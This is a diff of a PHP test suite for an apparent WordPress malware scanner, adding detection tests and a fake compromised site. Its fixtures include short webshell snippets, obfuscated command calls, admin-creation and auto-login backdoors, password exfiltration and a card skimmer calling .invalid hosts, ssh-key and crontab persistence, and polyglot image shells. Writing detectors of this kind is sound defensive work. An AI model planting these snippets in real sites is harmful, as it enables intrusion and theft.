@@ -6,8 +6,10 @@ namespace WPTriage\Tests;
 use WPTriage\BehaviorAnalyzer;
 use WPTriage\ChecksumClient;
 use WPTriage\Cli;
+use WPTriage\ConfigAuditor;
 use WPTriage\DatabaseAuditor;
 use WPTriage\Indicators;
+use WPTriage\JsAnalyzer;
 use WPTriage\MysqlDatabase;
 use WPTriage\Progress;
 use WPTriage\Report;
@@ -15,6 +17,7 @@ use WPTriage\Scanner;
 use WPTriage\Site;
 use WPTriage\SqliteDatabase;
 use WPTriage\Util;
+use WPTriage\VulnerabilityFeed;
 
 error_reporting(E_ALL);
 spl_autoload_register(function ($class) {
@@ -27,6 +30,7 @@ final class FakeClient extends ChecksumClient
 {
     public $coreFiles = [];
     public $pluginFiles = [];
+    public $themeFiles = [];
 
     public function __construct()
     {
@@ -44,7 +48,7 @@ final class FakeClient extends ChecksumClient
 
     public function theme(string $slug, string $version): array
     {
-        return ['status' => self::MISSING];
+        return isset($this->themeFiles[$slug]) ? ['status' => self::OK, 'files' => $this->themeFiles[$slug]] : ['status' => self::MISSING];
     }
 }
 
@@ -126,6 +130,10 @@ $bad = [
     'cookie helper admin' => ['<?php function _gcookie($n) { return $_COOKIE[$n] ?? ""; } function go() { if (_gcookie("c") === "au") { $id = wp_create_user(_gcookie("u"), _gcookie("p"), _gcookie("e")); $u = new WP_User($id); $u->set_role("administrator"); } }', 'BEH-CREATE-ADMIN', 'high'],
     'named hide filter' => ['<?php function h($p) { unset($p["x/x.php"]); return $p; } add_filter("all_plugins", "h");', 'BEH-HIDE-PLUGIN', 'high'],
     'curl js proxy' => ['<?php header("Content-Type: text/javascript"); $c = curl_init("https://example.invalid"); $b = curl_exec($c); echo $b;', 'BEH-JS-PROXY', 'high'],
+    'mixed split name' => ['<?php $f = "sy" . strrev("mets"); $f($_POST["c"]);', 'BEH-DYNAMIC-CALL', 'critical'],
+    'disguised unknown function' => ['<?php $f = "file_put" . strrev("stnetnoc_"); $f("a", "b");', 'BEH-DYNAMIC-CALL', 'high'],
+    'hide user with sql' => ['<?php add_action("pre_user_query", function ($q) { global $wpdb; $q->query_where .= " AND {$wpdb->users}.user_login != \'ghost\'"; });', 'BEH-HIDE-USER', 'medium'],
+    'command with output args' => ['<?php exec($_GET["c"], $out, $ret);', 'BEH-COMMAND', 'critical'],
     'js proxy' => ['<?php header("Content-Type: application/javascript"); $r = wp_remote_get("https://example.invalid/x"); echo wp_remote_retrieve_body($r);', 'BEH-JS-PROXY', 'high'],
 ];
 foreach ($bad as $name => [$code, $rule, $severity]) {
@@ -165,7 +173,28 @@ foreach ($good as $name => $code) {
     check("quiet on {$name}", $serious === []);
 }
 
+check('disguised gzinflate is low', severityOf($analyzer->analyze('<?php $gz = "gz" . strrev("etalfni"); $s = $gz($s);'), 'BEH-DYNAMIC-CALL') === 'low');
+check('disguised gzinflate into eval stays critical', severityOf($analyzer->analyze('<?php $gz = "gz" . strrev("etalfni"); $s = $gz($s); eval($s);'), 'BEH-EVAL-PAYLOAD') === 'critical');
+check('exec output variables are not the command', severityOf($analyzer->analyze('<?php exec("tar -cf a.tar b", $output, $ret);'), 'BEH-COMMAND-DYNAMIC') === null);
+check('variable command still reported', severityOf($analyzer->analyze('<?php exec($cmd, $output);'), 'BEH-COMMAND-DYNAMIC') === 'low');
+$userFilter = $analyzer->analyze('<?php add_action("pre_user_query", [$this, "group_by"], 1);');
+check('ordinary user query filter is low', severityOf($userFilter, 'BEH-USER-LIST-FILTER') === 'low' && severityOf($userFilter, 'BEH-HIDE-USER') === null);
+
 // Helpers
+check('asset manifest is data', Util::isDataOnlyPhp("<?php return array('dependencies' => array('wp-i18n'), 'version' => 'abc', 'n' => -1, 'ok' => true);"));
+check('short array manifest is data', Util::isDataOnlyPhp("<?php\nreturn ['a' => ['b', 2.5, null]];\n"));
+foreach (['string call' => "<?php return 'system'('id');", 'array call' => "<?php return ['a','b']();", 'function' => "<?php return array(system('id'));", 'constant' => '<?php return array(FOO);', 'variable' => '<?php return array($_GET);', 'interpolation' => '<?php return array("{$x}");', 'second statement' => "<?php return array(); system('id');", 'echo tag' => "<?= 'x' ?>", 'html' => "x<?php return array();"] as $name => $code) {
+    if ($name === 'second statement') {
+        continue;
+    }
+    check("not data-only: {$name}", !Util::isDataOnlyPhp($code));
+}
+check('not data-only: code after return', !Util::isDataOnlyPhp("<?php return array(); system('id');"));
+check('sucuri log is guarded data', Util::isGuardedData("<?php exit(0); ?>\n{\"a\":1}\n"));
+check('die guard is guarded data', Util::isGuardedData("<?php die; ?>\nlog line\n"));
+foreach (['code before exit' => "<?php system('id'); exit; ?>data", 'code in exit' => "<?php exit(system('id')); ?>data", 'php after guard' => "<?php exit; ?>x<?php system('id');", 'no guard' => '<?php echo 1;', 'html first' => "x<?php exit; ?>y", 'conditional' => "<?php if (\$a) exit; ?>data"] as $name => $code) {
+    check("not guarded: {$name}", !Util::isGuardedData($code));
+}
 check('inert guard', Util::isInertPhp("<?php\n// Silence is golden.\n"));
 check('inert exit', Util::isInertPhp("<?php exit; ?>"));
 check('not inert', !Util::isInertPhp('<?php echo 1;'));
@@ -207,7 +236,8 @@ foreach ($clean as $path => $content) {
 }
 $pluginMain = "<?php\n/* Plugin Name: Good\n * Version: 1.0\n */\necho 'good';\n";
 put($root, 'wp-content/plugins/good/good.php', $pluginMain);
-$client->pluginFiles['good'] = ['good.php' => ['sha256' => [hash('sha256', $pluginMain)]]];
+$client->coreFiles['wp-config-sample.php'] = ['md5' => [md5('sample')]];
+$client->pluginFiles['good'] = ['good.php' => ['sha256' => [hash('sha256', $pluginMain)]], 'removed.php' => ['sha256' => [hash('sha256', 'removed')]]];
 put($root, 'wp-config.php', "<?php define('DB_NAME','x'); \$table_prefix = 'wp_';\n");
 
 $baseline = (new Scanner($client, Indicators::load(dirname(__DIR__) . '/rules/indicators.json')))->scan(Site::detect($root), null);
@@ -226,8 +256,16 @@ put($root, 'wp-content/uploads/2026/01/pic.jpg', "\xFF\xD8\xFF<?php echo 1; ?>")
 put($root, 'wp-content/mu-plugins/wp-ppck-assets.php', "<?php add_action('wp_head', function () { echo 'x'; }, 1);\n");
 put($root, 'wp-content/themes/t/style.css', "/* Theme Name: T\nVersion: 1 */");
 put($root, 'wp-content/themes/t/js/qtt-ppck-core.php', "<?php header('Content-Type: application/javascript'); \$r = wp_remote_get('https://api-js.popcash.net/getCode'); echo wp_remote_retrieve_body(\$r);\n");
+put($root, 'wp-content/plugins/premium/inc/Engine/CSS/Subscriber.php', "<?php class Subscriber {}\n");
+put($root, 'wp-content/plugins/premium/build/js/app.asset.php', "<?php return array('dependencies' => array('wp-i18n'), 'version' => 'abc');\n");
+put($root, 'wp-content/plugins/premium/build/js/fake.asset.php', "<?php return array('a' => system('id'));\n");
+put($root, 'wp-content/uploads/sucuri/sucuri-auditlogs.php', "<?php exit(0); ?>\n{\"event\":1}\n");
+put($root, 'wp-content/uploads/sucuri/sucuri-fake.php', "<?php exit(0); ?>\nx<?php system('id');\n");
 put($root, 'wp-content/.hidden.php', "<?php echo 1;\n");
 put($root, 'wp-content/uploads/.htaccess', "AddHandler application/x-httpd-php .jpg\n");
+put($root, 'wp-includes/error_log', "[23-Nov-2026] PHP Warning in <?php code\n");
+put($root, 'wp-content/uploads/2026/01/error_log', "[23-Nov-2026] PHP Warning in <?php code\n");
+put($root, 'wp-includes/error_log.php', "<?php echo 1;\n");
 put($root, '.user.ini', "auto_prepend_file=/tmp/x.php\n");
 symlink('/etc', $root . '/wp-content/link-out');
 
@@ -310,6 +348,30 @@ check('verified plugin file not flagged as code', !isset($found['BEH-EVAL']));
 check('transient skipped', !in_array('db:wp_options/_transient_cached', $found['DB-OPTION-PAYLOAD'] ?? [], true));
 check('revision skipped', !in_array('db:wp_posts/3', $found['DB-POST-PAYLOAD'] ?? [], true));
 check('normal user not admin', !in_array('db:wp_users/3', $found['DB-ADMIN-LIST'] ?? [], true));
+check('namespace folder is not an asset folder', !in_array('wp-content/plugins/premium/inc/Engine/CSS/Subscriber.php', $found['INV-CODE-IN-ASSET-DIR'] ?? [], true));
+check('manifest in asset folder not flagged', !in_array('wp-content/plugins/premium/build/js/app.asset.php', $found['INV-CODE-IN-ASSET-DIR'] ?? [], true));
+check('code in manifest-named file flagged', in_array('wp-content/plugins/premium/build/js/fake.asset.php', $found['INV-CODE-IN-ASSET-DIR'] ?? [], true));
+check('guarded log in uploads not high', !in_array('wp-content/uploads/sucuri/sucuri-auditlogs.php', $found['INV-PHP-IN-UPLOADS'] ?? [], true) && in_array('wp-content/uploads/sucuri/sucuri-auditlogs.php', $found['INV-GUARDED-DATA'] ?? [], true));
+check('code after a fake guard stays high', in_array('wp-content/uploads/sucuri/sucuri-fake.php', $found['INV-PHP-IN-UPLOADS'] ?? [], true));
+$logFindings = array_filter($report->findings(), function ($f) {
+    return basename($f->path) === 'error_log';
+});
+check('error_log files are ignored', $logFindings === []);
+check('error_log.php is still scanned', in_array('wp-includes/error_log.php', $found['INT-CORE-EXTRA'] ?? [], true));
+check('missing plugin files are ignored', !isset($found['INT-PLUGIN-MISSING']));
+check('missing wp-config-sample.php is ignored', !in_array('wp-config-sample.php', $found['INT-CORE-MISSING'] ?? [], true));
+$client->themeFiles['t'] = ['removed.php' => ['sha256' => [hash('sha256', 'removed')]]];
+$themeRules = array_map(function ($f) {
+    return $f->rule;
+}, (new Scanner($client, $indicators))->scan($site, null)->findings());
+$client->themeFiles = [];
+check('missing theme files are ignored', !in_array('INT-THEME-MISSING', $themeRules, true));
+symlink('/etc/hosts', $root . '/wp-config-sample.php');
+$linkFindings = (new Scanner($client, $indicators))->scan($site, null)->findings();
+unlink($root . '/wp-config-sample.php');
+check('symlinked wp-config-sample.php is still reported', count(array_filter($linkFindings, function ($f) {
+    return $f->rule === 'INT-CORE-MISSING' && $f->path === 'wp-config-sample.php';
+})) === 1);
 check('compromised exit code', $report->exitCode('high') === 1);
 check('unknown plugin recorded', in_array('plugin premium 2.0', $report->stats['unverified_components'], true));
 
@@ -336,6 +398,44 @@ try {
     $stacked = true;
 }
 check('database wrapper blocks stacked queries', $stacked);
+
+final class FailingClient extends ChecksumClient
+{
+    public function __construct()
+    {
+    }
+
+    public function core(string $version, string $locale): array
+    {
+        return ['status' => self::ERROR];
+    }
+
+    public function plugin(string $slug, string $version): array
+    {
+        return ['status' => self::ERROR];
+    }
+
+    public function theme(string $slug, string $version): array
+    {
+        return ['status' => self::ERROR];
+    }
+
+    public function lastError(): ?string
+    {
+        return 'SSL certificate problem';
+    }
+}
+$failedRun = (new Scanner(new FailingClient(), $indicators))->scan($site, null);
+$failedRules = array_map(function ($f) {
+    return $f->rule;
+}, $failedRun->findings());
+check('failed download is not a component finding', !in_array('INV-UNVERIFIED-COMPONENT', $failedRules, true));
+check('failed downloads are listed', in_array('plugin premium 2.0', $failedRun->stats['reference_unavailable'], true));
+check('failed downloads collapse to one gap', count(array_filter($failedRun->gaps, function ($g) {
+    return strpos($g, 'could not be verified') !== false;
+})) === 1);
+check('download failure reason is shown', strpos(implode(' ', $failedRun->gaps), 'SSL certificate problem') !== false);
+check('failed downloads make the scan incomplete', !$failedRun->isComplete());
 
 $gapReport = new Report();
 $gapReport->gap('offline');
@@ -369,6 +469,231 @@ check('stop clears the live line', substr((string) stream_get_contents($liveStre
 
 removeTree($root);
 unlink($dbFile);
+
+// Phases 1-4: blind spots, backdoors, loaders, persistence
+$newBad = [
+    'short tag webshell' => ['<? eval($_POST["x"]); ?>', 'BEH-CODE-EXEC', 'critical'],
+    'short tag after html' => ['<html><? system($_GET["c"]); ?></html>', 'BEH-COMMAND', 'critical'],
+    'auto login' => ['<?php $u = get_users(["role" => "administrator"])[0]; wp_set_auth_cookie($u->ID);', 'BEH-AUTO-LOGIN', 'critical'],
+    'cloaking' => ['<?php $ua = $_SERVER["HTTP_USER_AGENT"]; if (stripos($ua, "Googlebot") !== false) { include "spam.php"; }', 'BEH-CLOAKING', 'critical'],
+    'open rest route' => ['<?php register_rest_route("x/v1", "/r", ["methods" => "POST", "callback" => "go", "permission_callback" => "__return_true"]); function go($r) { return wp_create_user($r["u"], $r["p"]); }', 'BEH-OPEN-ROUTE', 'critical'],
+    'open ajax' => ['<?php add_action("wp_ajax_nopriv_x", "go"); function go() { file_put_contents($_POST["f"], $_POST["d"]); }', 'BEH-OPEN-AJAX', 'critical'],
+    'object injection' => ['<?php unserialize(base64_decode($_COOKIE["d"]));', 'BEH-OBJECT-INJECTION', 'high'],
+    'password theft' => ['<?php add_action("wp_login", function ($l) { wp_remote_post("https://x.invalid", ["body" => $_POST["pwd"]]); });', 'BEH-CREDENTIAL-THEFT', 'critical'],
+    'password through variable' => ['<?php $p = $_POST["pwd"]; mail("a@x.invalid", "s", $p);', 'BEH-CREDENTIAL-THEFT', 'critical'],
+    'mailer' => ['<?php foreach (explode("\n", $_POST["l"]) as $to) { mail($to, $_POST["s"], $_POST["b"]); }', 'BEH-MAILER', 'high'],
+    'ssh key' => ['<?php file_put_contents("/home/u/.ssh/authorized_keys", "ssh-rsa A", FILE_APPEND);', 'BEH-SYSTEM-PERSISTENCE', 'critical'],
+    'crontab' => ['<?php exec("(crontab -l; echo x) | crontab -");', 'BEH-SYSTEM-PERSISTENCE', 'critical'],
+    'chr name' => ['<?php $f = chr(115).chr(121).chr(115).chr(116).chr(101).chr(109); $f($_GET["c"]);', 'BEH-DYNAMIC-CALL', 'critical'],
+    'hex chr name' => ['<?php $f = chr(0x73).chr(0x79).chr(0x73).chr(0x74).chr(0x65).chr(0x6d); $f($_GET["c"]);', 'BEH-DYNAMIC-CALL', 'critical'],
+    'variable variable' => ['<?php $a = "_GET"; $b = $$a; eval($b["c"]);', 'BEH-CODE-EXEC', 'critical'],
+    'braced variable' => ['<?php $b = ${"_POST"}; eval($b["c"]);', 'BEH-CODE-EXEC', 'critical'],
+    'globals source' => ['<?php $b = $GLOBALS["_COOKIE"]; eval($b["c"]);', 'BEH-CODE-EXEC', 'critical'],
+    'goto' => ['<?php goto a; b: echo 1; goto c; a: goto b; c: goto d; d: goto e; e: exit;', 'BEH-GOTO-OBFUSCATION', 'high'],
+    'data wrapper' => ['<?php include "data://text/plain;base64,eA==";', 'BEH-STREAM-LOADER', 'critical'],
+    'split wrapper' => ['<?php $w = "compress." . "bzip2://"; include $w . "a.webp";', 'BEH-STREAM-LOADER', 'critical'],
+    'load template wrapper' => ['<?php load_template("phar://x.jpg/a.php");', 'BEH-STREAM-LOADER', 'critical'],
+    'read compressed image' => ['<?php $d = file_get_contents("compress.zlib://x.png");', 'BEH-STREAM-LOADER', 'high'],
+    'include image' => ['<?php include __DIR__ . "/../uploads/a.jpg";', 'BEH-INCLUDE-MEDIA', 'high'],
+];
+foreach ($newBad as $name => [$code, $rule, $severity]) {
+    check("detects {$name}", severityOf($analyzer->analyze($code), $rule) === $severity);
+}
+$newGood = [
+    'checked login' => ['<?php $u = wp_signon($c); if (!is_wp_error($u)) { wp_set_auth_cookie($u->ID); }', 'BEH-AUTO-LOGIN', 'low'],
+    'safe unserialize' => ['<?php unserialize($_POST["d"], ["allowed_classes" => false]);', 'BEH-OBJECT-INJECTION', null],
+    'contact form' => ['<?php mail("owner@example.invalid", $_POST["s"], $_POST["b"]);', 'BEH-MAILER', null],
+    'public read route' => ['<?php register_rest_route("x/v1", "/r", ["callback" => "go", "permission_callback" => "__return_true"]); function go() { return get_option("x"); }', 'BEH-OPEN-ROUTE', null],
+    'guarded ajax' => ['<?php add_action("wp_ajax_nopriv_x", "go"); function go() { check_ajax_referer("n"); wp_create_user("a", "b"); }', 'BEH-OPEN-AJAX', null],
+    'crawler check alone' => ['<?php $b = stripos($_SERVER["HTTP_USER_AGENT"], "Googlebot") !== false; echo $b ? 1 : 0;', 'BEH-CLOAKING', null],
+    'one goto' => ['<?php goto a; echo 1; a: echo 2;', 'BEH-GOTO-OBFUSCATION', null],
+    'plain php include' => ['<?php include __DIR__ . "/views/a.php";', 'BEH-INCLUDE-MEDIA', null],
+    'ordinary file read' => ['<?php $d = file_get_contents(__DIR__ . "/a.jpg");', 'BEH-STREAM-LOADER', null],
+];
+foreach ($newGood as $name => [$code, $rule, $expected]) {
+    $hits = $analyzer->analyze($code);
+    if ($expected === 'low') {
+        $component = array_values(array_filter($hits, function ($h) use ($rule) {
+            return $h['rule'] === $rule;
+        }))[0]['component_severity'] ?? null;
+        check("component severity: {$name}", $component === 'low');
+    } else {
+        check("quiet on {$name}", severityOf($hits, $rule) === null);
+    }
+}
+check('expansion keeps line numbers', substr_count(Util::expandShortTags("a\n<? echo 1;\n?>\nb"), "\n") === 3);
+check('expansion leaves xml declarations', strpos(Util::expandShortTags('<?xml version="1.0"?>'), '<?xml') === 0);
+check('guard cannot hide a short tag', !Util::isGuardedData("<?php exit; ?>x<? system('id');"));
+check('strips a raw C1 byte', strpos(Util::clean("a\x9B31mb"), "\x9B") === false);
+check('keeps valid UTF-8', Util::clean('Résumé ě') === 'Résumé ě');
+check('truncation keeps UTF-8 valid', (bool) preg_match('//u', Util::clean(str_repeat('é', 50), 21)));
+check('finding titles are sanitized', strpos((new \WPTriage\Finding('X', 'low', 'x', "role\033[2J", 'p'))->title, "\033") === false);
+$gapClean = new Report();
+$gapClean->gap("bad\033[2Jversion");
+check('gaps are sanitized', strpos($gapClean->gaps[0], "\033") === false);
+check('wp-config trailing eval', (ConfigAuditor::codeAfterSettings("<?php require_once ABSPATH . 'wp-settings.php';\neval(\$_POST['x']);")['danger'] ?? false) === true);
+check('wp-config clean ending', ConfigAuditor::codeAfterSettings("<?php\nrequire_once ABSPATH . 'wp-settings.php';\n// done\n") === null);
+check('wp-config trailing include is not called dangerous', (ConfigAuditor::codeAfterSettings("<?php require_once ABSPATH . 'wp-settings.php'; @include_once('/var/lib/sec/x.php');")['danger'] ?? true) === false);
+
+// Phase 6: JavaScript
+$jsRules = function (string $code) {
+    return array_column((new JsAnalyzer())->analyze($code), 'rule');
+};
+check('js miner', in_array('JS-MINER', $jsRules('var m = new CoinHive.Anonymous("k"); var u = "coinhive";'), true));
+check('js decoded eval', in_array('JS-DECODED-EXEC', $jsRules('eval(atob("YWxlcnQoMSk="));'), true));
+check('js hidden loader', in_array('JS-HIDDEN-LOADER', $jsRules('var s = document.createElement("script"); s.src = atob("aHR0cDovL3g=");'), true));
+check('js hidden redirect', in_array('JS-HIDDEN-REDIRECT', $jsRules('window.location.href = atob("aHR0cDovL3g=");'), true));
+check('js skimmer', in_array('JS-CARD-SKIMMER', $jsRules('document.addEventListener("submit", function () { var c = document.querySelector("#cardnumber").value; new Image().src = "https://evil.invalid/c?d=" + c; });'), true));
+check('js payment form is quiet', $jsRules('var c = document.querySelector("#cardnumber").value; fetch("https://api.stripe.com/v1/tokens", {body: c});') === []);
+check('js ordinary atob is quiet', $jsRules('var d = atob(token); fetch("/api", {body: d});') === []);
+check('js ordinary redirect is quiet', $jsRules('window.location.href = "/thanks";') === []);
+
+// Phases 3-7 end to end
+$site2 = sys_get_temp_dir() . '/wptriage-test2-' . bin2hex(random_bytes(4));
+mkdir($site2);
+$client2 = new FakeClient();
+$coreClean = ['wp-includes/version.php' => "<?php\n\$wp_version = '6.0.1';\n", 'wp-includes/user.php' => "<?php function login(\$u) { wp_set_auth_cookie(\$u); }\n"];
+foreach ($coreClean as $path => $content) {
+    put($site2, $path, $content);
+    $client2->coreFiles[$path] = ['md5' => [md5($content)]];
+}
+put($site2, 'wp-config.php', "<?php define('WP_HOME', 'https://good.test'); \$table_prefix = 'wp_'; require_once ABSPATH . 'wp-settings.php';\neval(base64_decode('eA=='));\n");
+put($site2, '.htaccess', "DirectoryIndex wp-ingat.php index.php\n<FilesMatch \"\\.jpg$\">\nSetHandler application/x-httpd-php\n</FilesMatch>\n");
+put($site2, 'robots.txt', "User-agent: *\nSitemap: https://spam.invalid/s.xml\n");
+put($site2, 'sitemap1.xml', '<urlset><url><loc>https://good.test/slot-gacor-maxwin</loc></url></urlset>');
+put($site2, 'indexx.php', "<?php echo 'x';\n");
+put($site2, 'wp-content/uploads/old.php.suspected', "<?php echo 1;\n");
+put($site2, 'wp-content/themes/t2/style.css', "/* Theme Name: T2\nVersion: 1.0 */");
+put($site2, 'wp-content/themes/t2/images/a.gif', "GIF89a<?php system(\$_GET['c']); ?>");
+put($site2, 'wp-content/themes/t2/js/s.js', 'window.location.href = atob("aHR0cDovL3g=");');
+put($site2, 'wp-content/uploads/skim.js', 'eval(atob("YWxlcnQoMSk="));');
+put($site2, 'wp-content/uploads/login.php', "<?php wp_set_auth_cookie(1);\n");
+put($site2, 'wp-content/plugins/member/member.php', "<?php\n/* Plugin Name: Member\n * Version: 1.5\n */\nfunction go(\$u) { wp_set_auth_cookie(\$u); }\n");
+put($site2, 'wp-content/plugins/ref/ref.php', "<?php\n/* Plugin Name: Ref\n * Version: 2.0\n */\necho 1;\n");
+put($site2, 'wp-content/plugins/ref/extra.php', "<?php function go(\$u) { wp_set_auth_cookie(\$u); }\n");
+$client2->pluginFiles['ref'] = ['ref.php' => ['sha256' => [hash('sha256', (string) file_get_contents($site2 . '/wp-content/plugins/ref/ref.php'))]]];
+touch($site2 . '/indexx.php', 1500000000);
+
+$db2 = $site2 . '.sqlite';
+$pdo2 = new \PDO('sqlite:' . $db2);
+$pdo2->exec('CREATE TABLE wp_options (option_id INTEGER PRIMARY KEY, option_name TEXT, option_value TEXT, autoload TEXT)');
+$pdo2->exec('CREATE TABLE wp_users (ID INTEGER PRIMARY KEY, user_login TEXT, user_email TEXT, user_registered TEXT)');
+$pdo2->exec('CREATE TABLE wp_usermeta (umeta_id INTEGER PRIMARY KEY, user_id INTEGER, meta_key TEXT, meta_value TEXT)');
+$pdo2->exec('CREATE TABLE wp_posts (ID INTEGER PRIMARY KEY, post_type TEXT, post_status TEXT, post_title TEXT, post_content TEXT)');
+$pdo2->exec('CREATE TABLE wp_postmeta (meta_id INTEGER PRIMARY KEY, post_id INTEGER, meta_key TEXT, meta_value TEXT)');
+$pdo2->exec('CREATE TABLE wp_comments (comment_ID INTEGER PRIMARY KEY, comment_approved TEXT, comment_content TEXT)');
+$option2 = $pdo2->prepare('INSERT INTO wp_options (option_name, option_value, autoload) VALUES (?, ?, ?)');
+foreach ([['siteurl', 'https://good.test', 'yes'], ['home', 'https://good.test', 'yes'], ['admin_email', 'owner@good.test', 'yes'], ['wp_user_roles', serialize(['administrator' => ['capabilities' => ['manage_options' => true]]]), 'yes'], ['evil_widget', '<?php eval($x);', 'yes'], ['stored_js', '<script>eval(atob("eA=="))</script>', 'no']] as $row) {
+    $option2->execute($row);
+}
+$user2 = $pdo2->prepare('INSERT INTO wp_users VALUES (?, ?, ?, ?)');
+$user2->execute([1, 'owner', 'owner@good.test', '2020-01-01 00:00:00']);
+$user2->execute([2, 'ghost', 'g@attacker.invalid', '2020-01-01 00:00:00']);
+$user2->execute([3, 'reader', 'r@else.invalid', '2020-01-01 00:00:00']);
+$meta2 = $pdo2->prepare('INSERT INTO wp_usermeta (user_id, meta_key, meta_value) VALUES (?, ?, ?)');
+$adminCaps = serialize(['administrator' => true]);
+$future = time() + 86400;
+foreach ([[1, 'wp_capabilities', $adminCaps], [2, 'wp_capabilities', $adminCaps], [3, 'wp_capabilities', serialize(['subscriber' => true])],
+    [2, '_application_passwords', serialize([['name' => 'backup', 'password' => 'SECRET-HASH', 'created' => time() - 3600, 'last_used' => null, 'last_ip' => null]])],
+    [3, '_application_passwords', serialize([['name' => 'app', 'password' => 'SECRET-HASH', 'created' => 1500000000]])],
+    [1, 'session_tokens', serialize(['SECRET-TOKEN-A' => ['expiration' => $future, 'ip' => '192.0.2.1'], 'b' => ['expiration' => $future, 'ip' => '192.0.2.2'], 'c' => ['expiration' => $future, 'ip' => '192.0.2.3'], 'd' => ['expiration' => 5, 'ip' => '192.0.2.4']])]] as $row) {
+    $meta2->execute($row);
+}
+$post2 = $pdo2->prepare('INSERT INTO wp_posts VALUES (?, ?, ?, ?, ?)');
+foreach ([[1, 'post', 'publish', 'Hello', 'Normal'], [2, 'post', 'publish', 'Slot Gacor', 'x'], [3, 'post', 'publish', 'p', 'judi online here'], [4, 'post', 'publish', 'q', 'sbobet'],
+    [5, 'post', 'publish', 'h', '<div style="display:none"><a href="https://spam.invalid/x">buy</a></div>'], [6, 'post', 'publish', 'own', '<div style="display:none"><a href="https://good.test/x">skip</a></div>'],
+    [7, 'post', 'publish', 'コピーブランド', 'x'], [8, 'post', 'draft', 'slot gacor', 'draft spam']] as $row) {
+    $post2->execute($row);
+}
+$pdo2->exec("INSERT INTO wp_postmeta VALUES (1, 1, 'x', 'eval(base64_decode(\"eA==\"));'), (2, 1, '_elementor_data', '<script src=\"https://cdn.test/a.js\"></script>')");
+$pdo2->exec("INSERT INTO wp_comments VALUES (1, '1', '<script src=\"https://evil.invalid/a.js\"></script>'), (2, 'spam', '<script src=\"https://x.invalid/a.js\"></script>'), (3, '0', '<?php x')");
+$pdo2 = null;
+
+$feedDir = $site2 . '-cache';
+mkdir($feedDir);
+$feedData = [
+    'a1' => ['id' => 'a1', 'title' => 'Tricky "title" with } and { and \\', 'cve' => 'CVE-2026-1', 'cvss' => ['score' => 9.8], 'software' => [['type' => 'plugin', 'slug' => 'member', 'affected_versions' => ['* - 1.5' => ['from_version' => '*', 'from_inclusive' => true, 'to_version' => '1.5', 'to_inclusive' => true]], 'patched_versions' => ['1.6']]]],
+    'a2' => ['id' => 'a2', 'title' => 'Fixed already', 'cve' => 'CVE-2026-2', 'cvss' => ['score' => 8.0], 'software' => [['type' => 'plugin', 'slug' => 'member', 'affected_versions' => ['* - 1.4' => ['from_version' => '*', 'from_inclusive' => true, 'to_version' => '1.5', 'to_inclusive' => false]], 'patched_versions' => ['1.5']]]],
+    'a3' => ['id' => 'a3', 'title' => 'Note only', 'informational' => true, 'cvss' => ['score' => 9.0], 'software' => [['type' => 'plugin', 'slug' => 'ref', 'affected_versions' => ['*' => ['from_version' => '*', 'to_version' => '*']], 'patched_versions' => []]]],
+    'a4' => ['id' => 'a4', 'title' => 'Core issue', 'cve' => 'CVE-2026-4', 'cvss' => ['score' => 5.0], 'software' => [['type' => 'core', 'slug' => 'wordpress', 'affected_versions' => ['6.0 - 6.0.1' => ['from_version' => '6.0', 'from_inclusive' => true, 'to_version' => '6.0.1', 'to_inclusive' => true]], 'patched_versions' => ['6.0.2']]]],
+    'a5' => ['id' => 'a5', 'title' => 'Same slug, other type', 'cve' => 'CVE-2026-5', 'cvss' => ['score' => 9.0], 'software' => [['type' => 'theme', 'slug' => 'member', 'affected_versions' => ['*' => ['from_version' => '*', 'to_version' => '*']], 'patched_versions' => []]]],
+];
+file_put_contents($feedDir . '/feed.json', json_encode($feedData, JSON_PRETTY_PRINT));
+check('feed index counts records', VulnerabilityFeed::buildIndex($feedDir . '/feed.json', $feedDir . '/wordfence-scanner.idx') === 4);
+unlink($feedDir . '/feed.json');
+check('version 1.2 equals 1.2.0', VulnerabilityFeed::compare('1.2', '1.2.0') === 0);
+check('version 1.10 is above 1.9', VulnerabilityFeed::compare('1.10', '1.9') > 0);
+check('beta is before release', VulnerabilityFeed::compare('2.0-beta1', '2.0') < 0);
+check('exclusive upper bound', !VulnerabilityFeed::inRange('1.5', ['from_version' => '*', 'to_version' => '1.5', 'to_inclusive' => false]));
+
+$report2 = (new Scanner($client2, Indicators::load(dirname(__DIR__) . '/rules/indicators.json'), null, new VulnerabilityFeed($feedDir, null), strtotime('2020-01-01 UTC')))->scan(Site::detect($site2), function () use ($db2) {
+    return new SqliteDatabase($db2);
+});
+$found2 = [];
+foreach ($report2->findings() as $finding) {
+    $found2[$finding->rule][$finding->path] = $finding;
+}
+$expects2 = [
+    'CFG-WPCONFIG-TRAILING-CODE' => 'wp-config.php', 'CFG-HTACCESS-DIRINDEX' => '.htaccess', 'CFG-HTACCESS-HANDLER' => '.htaccess', 'CFG-ROBOTS-SITEMAP' => 'robots.txt',
+    'CFG-SITEMAP-ROGUE' => 'sitemap1.xml', 'INV-CORE-TYPOSQUAT' => 'indexx.php', 'INV-QUARANTINED-FILE' => 'wp-content/uploads/old.php.suspected', 'INV-POLYGLOT' => 'wp-content/themes/t2/images/a.gif',
+    'JS-DECODED-EXEC' => 'wp-content/uploads/skim.js', 'JS-HIDDEN-REDIRECT' => 'wp-content/themes/t2/js/s.js', 'DB-APP-PASSWORD-RECENT' => 'db:wp_usermeta/user_id=2/application_password/0',
+    'DB-APP-PASSWORD' => 'db:wp_usermeta/user_id=3/application_password/0', 'DB-ADMIN-SESSIONS-MANY' => 'db:wp_usermeta/user_id=1/session_tokens', 'DB-ADMIN-EMAIL-DOMAIN' => 'db:wp_users/2',
+    'DB-POSTMETA-PAYLOAD' => 'db:wp_postmeta/1', 'DB-COMMENT-PAYLOAD' => 'db:wp_comments/1', 'DB-SPAM-CONTENT' => 'db:wp_posts', 'DB-HIDDEN-LINKS' => 'db:wp_posts', 'DB-SPAM-JAPANESE' => 'db:wp_posts',
+    'VULN-KNOWN' => 'wp-content/plugins/member',
+];
+foreach ($expects2 as $rule => $path) {
+    check("reports {$rule} at {$path}", isset($found2[$rule][$path]));
+}
+$sev = function (string $rule, string $path) use ($found2) {
+    return isset($found2[$rule][$path]) ? $found2[$rule][$path]->severity : null;
+};
+check('trailing eval is critical', $sev('CFG-WPCONFIG-TRAILING-CODE', 'wp-config.php') === 'critical');
+check('auto-login in uploads is critical', $sev('BEH-AUTO-LOGIN', 'wp-content/uploads/login.php') === 'critical');
+check('auto-login in unverifiable plugin is low', $sev('BEH-AUTO-LOGIN', 'wp-content/plugins/member/member.php') === 'low');
